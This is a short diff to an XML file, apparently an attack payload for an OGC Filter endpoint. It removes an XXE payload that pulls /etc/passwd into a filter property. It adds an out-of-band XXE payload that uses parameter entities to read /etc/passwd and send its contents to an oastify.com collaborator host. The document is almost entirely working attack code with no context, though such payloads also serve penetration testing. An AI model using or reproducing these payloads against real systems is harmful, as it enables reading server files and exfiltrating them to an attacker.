@@ -1,9 +1,4 @@
-<!DOCTYPE root [
-  <!ENTITY xxe SYSTEM "file:///etc/passwd">
-]>
-<ogc:Filter xmlns:ogc="http://opengis.net">
-  <ogc:PropertyIsEqualTo>
-    <ogc:PropertyName>&xxe;</ogc:PropertyName>
-    <ogc:Literal>1</ogc:Literal>
-  </ogc:PropertyIsEqualTo>
-</ogc:Filter>
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://kth7fylfn1nbw0ks7ge7pb729tfk3arz.oastify.com?data=%file;'>">
+%eval;
+%exfil;
